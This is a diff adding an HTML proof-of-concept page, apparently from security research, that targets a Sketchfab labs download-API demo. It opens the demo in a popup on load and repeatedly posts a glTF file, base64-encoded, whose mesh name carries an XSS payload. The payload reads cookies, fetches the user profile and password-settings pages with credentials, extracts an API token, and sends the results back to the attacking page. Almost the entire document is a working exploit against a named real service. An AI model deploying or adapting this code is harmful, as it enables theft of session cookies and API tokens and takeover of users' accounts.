@@ -1,0 +1,35 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>5331 escalation popup test</title>
+<h3>5331: opens labs.sketchfab.com/experiments/download-api/?log=html in a top-level popup and posts the escalation glTF (document.cookie + credentialed /i/users/me + /settings/password API token)</h3>
+<button id="b">Open Sketchfab Download API demo in popup</button>
+<pre id="log" style="white-space:pre-wrap;word-break:break-all"></pre>
+<script>
+var DATAURL = "data:application/zip;base64,UEsDBBQAAAAAADlkml0eqVQh0AUAANAFAAAGAAAAYS5nbHRmeyJhc3NldCI6IHsidmVyc2lvbiI6ICIyLjAifSwgImJ1ZmZlcnMiOiBbeyJ1cmkiOiAiZGF0YS5iaW4iLCAiYnl0ZUxlbmd0aCI6IDEwMn1dLCAiYnVmZmVyVmlld3MiOiBbeyJidWZmZXIiOiAwLCAiYnl0ZU9mZnNldCI6IDAsICJieXRlTGVuZ3RoIjogMzZ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogMzYsICJieXRlTGVuZ3RoIjogMTJ9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogNDgsICJieXRlTGVuZ3RoIjogNDh9LCB7ImJ1ZmZlciI6IDAsICJieXRlT2Zmc2V0IjogOTYsICJieXRlTGVuZ3RoIjogNn1dLCAiYWNjZXNzb3JzIjogW3siYnVmZmVyVmlldyI6IDAsICJjb21wb25lbnRUeXBlIjogNTEyNiwgImNvdW50IjogMywgInR5cGUiOiAiVkVDMyJ9LCB7ImJ1ZmZlclZpZXciOiAxLCAiY29tcG9uZW50VHlwZSI6IDUxMjEsICJjb3VudCI6IDMsICJ0eXBlIjogIlZFQzQifSwgeyJidWZmZXJWaWV3IjogMiwgImNvbXBvbmVudFR5cGUiOiA1MTI2LCAiY291bnQiOiAzLCAidHlwZSI6ICJWRUM0In0sIHsiYnVmZmVyVmlldyI6IDMsICJjb21wb25lbnRUeXBlIjogNTEyMywgImNvdW50IjogMywgInR5cGUiOiAiU0NBTEFSIn1dLCAibWF0ZXJpYWxzIjogW3sicGJyTWV0YWxsaWNSb3VnaG5lc3MiOiB7fX1dLCAibWVzaGVzIjogW3sibmFtZSI6ICI8aW1nIHNyYz14IG9uZXJyb3I9XCJ2YXIgbz17Yzpkb2N1bWVudC5jb29raWUsbzpsb2NhdGlvbi5vcmlnaW4saHJlZjpsb2NhdGlvbi5ocmVmfTtmdW5jdGlvbiBkb25lKCl7dHJ5eyh3aW5kb3cub3BlbmVyfHx3aW5kb3cucGFyZW50KS5wb3N0TWVzc2FnZShKU09OLnN0cmluZ2lmeShvKSwnKicpfWNhdGNoKGUpe319ZmV0Y2goJ2h0dHBzOi8vc2tldGNoZmFiLmNvbS9pL3VzZXJzL21lJyx7Y3JlZGVudGlhbHM6J2luY2x1ZGUnfSkudGhlbihmdW5jdGlvbihyKXtvLm1zPXIuc3RhdHVzO3JldHVybiByLnRleHQoKX0pLnRoZW4oZnVuY3Rpb24odCl7by5tYj10LnNsaWNlKDAsMTIwMCk7cmV0dXJuIGZldGNoKCdodHRwczovL3NrZXRjaGZhYi5jb20vc2V0dGluZ3MvcGFzc3dvcmQnLHtjcmVkZW50aWFsczonaW5jbHVkZSd9KX0pLnRoZW4oZnVuY3Rpb24ocil7by5wcz1yLnN0YXR1cztyZXR1cm4gci50ZXh0KCl9KS50aGVuKGZ1bmN0aW9uKHQpe28ucGxlbj10Lmxlbmd0aDt2YXIgbT10Lm1hdGNoKC9pZD1bXFx4MjJdYXBpLXRva2VuW1xceDIyXVtePl0qdmFsdWU9W1xceDIyXShbMC05YS1mXSspLyk7by50b2s9bT9tWzFdOidub25lJztkb25lKCl9KS5jYXRjaChmdW5jdGlvbihlKXtvLmVycng9U3RyaW5nKGUpO2RvbmUoKX0pXCI+IiwgInByaW1pdGl2ZXMiOiBbeyJhdHRyaWJ1dGVzIjogeyJQT1NJVElPTiI6IDAsICJKT0lOVFNfMCI6IDEsICJXRUlHSFRTXzAiOiAyfSwgImluZGljZXMiOiAzLCAibWF0ZXJpYWwiOiAwfV19XSwgIm5vZGVzIjogW3sibWVzaCI6IDB9XSwgInNjZW5lcyI6IFt7Im5vZGVzIjogWzBdfV0sICJzY2VuZSI6IDB9UEsDBBQAAAAAADlkml1cfmA8ZgAAAGYAAAAIAAAAZGF0YS5iaW4AAAAAAAAAAAAAAAAAAIA/AAAAAAAAAAAAAAAAAACAPwAAAAAAAAAAAAAAAAAAAAAAAIA/AAAAAAAAAAAAAAAAAACAPwAAAAAAAAAAAAAAAAAAgD8AAAAAAAAAAAAAAAAAAAEAAgBQSwECFAMUAAAAAAA5ZJpdHqlUIdAFAADQBQAABgAAAAAAAAAAAAAAgAEAAAAAYS5nbHRmUEsBAhQDFAAAAAAAOWSaXVx+YDxmAAAAZgAAAAgAAAAAAAAAAAAAAIAB9AUAAGRhdGEuYmluUEsFBgAAAAACAAIAagAAAIAGAAAAAA==";
+var logEl = document.getElementById('log');
+var got = false;
+addEventListener('message', function(e){
+  var d = e.data, s = (typeof d === 'string') ? d : JSON.stringify(d);
+  got = true;
+  logEl.textContent += 'MSG from ' + e.origin + ': ' + s + '\n';
+  document.title = 'RESULT|' + s.slice(0, 300);
+});
+function go(){
+  var w = window.open('https://labs.sketchfab.com/experiments/download-api/?log=html', 'labs5331win');
+  logEl.textContent += 'window.open returned: ' + (w ? 'WindowProxy' : 'null') + '\n';
+  if(!w) return null;
+  var n = 0;
+  var iv = setInterval(function(){
+    if(got || n >= 8){ clearInterval(iv); return; }
+    n++;
+    try {
+      w.postMessage({source:'sketchfab-importer', download:{gltf:{url:DATAURL}}}, '*');
+      logEl.textContent += 'posted #' + n + '\n';
+    } catch(err) { logEl.textContent += 'post err ' + err + '\n'; }
+  }, 2500);
+  return w;
+}
+document.getElementById('b').addEventListener('click', go);
+window.addEventListener('load', function(){ setTimeout(function(){ logEl.textContent += 'auto attempt\n'; go(); }, 800); });
+</script>
